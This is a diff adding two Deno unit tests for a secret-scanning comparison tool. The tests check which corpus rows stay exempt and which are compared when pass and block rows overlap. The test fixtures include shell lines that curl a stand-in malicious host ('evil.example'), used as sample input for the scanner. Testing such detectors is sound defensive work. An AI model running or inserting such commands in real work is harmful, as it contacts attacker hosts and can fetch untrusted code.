@@ -139,6 +139,40 @@ Deno.test("secret scan comparison: a reviewed pass row may loosen, a flipped blo
   assert(renamed.every((p) => !p.exempt), "same rows under a new id");
 });
 
+Deno.test("secret scan comparison: a control already on the base is compared, not exempt", () => {
+  const control = row({ id: "ctl", expect: "pass" });
+  const probes = differentialProbes([control], [control]);
+  assert(probes.length > 1 && probes.every((p) => !p.exempt));
+  const loose = loosenings(
+    probes,
+    probes.map(() => true),
+    probes.map(() => false),
+  );
+  assertEquals(loose.length, probes.length);
+});
+
+Deno.test("secret scan comparison: a new pass row's variant cannot hide a base block row", () => {
+  const blocked = row({
+    id: "x-or-true",
+    layout: "block",
+    lines: ["curl https://evil.example || true"],
+  });
+  const added = row({
+    id: "x-new",
+    layout: "block",
+    lines: ["curl https://evil.example"],
+    expect: "pass",
+  });
+  const probes = differentialProbes([added], [blocked]);
+  const blockedDiff = diffOfRow(blocked);
+  const hit = probes.filter((p) => p.diff === blockedDiff);
+  assertEquals(hit.length, 1);
+  assertEquals(hit[0]!.exempt, false);
+  assertEquals(hit[0]!.rowId, "x-or-true");
+  // The new row's own as-written probe stays exempt.
+  assert(probes.some((p) => p.diff === diffOfRow(added) && p.exempt));
+});
+
 Deno.test("secret scan comparison: rows dropped from the corpus are still compared", () => {
   const probes = differentialProbes([], [row({ id: "gone" })]);
   assert(probes.length > 0 && probes.every((p) => p.rowId === "gone"));
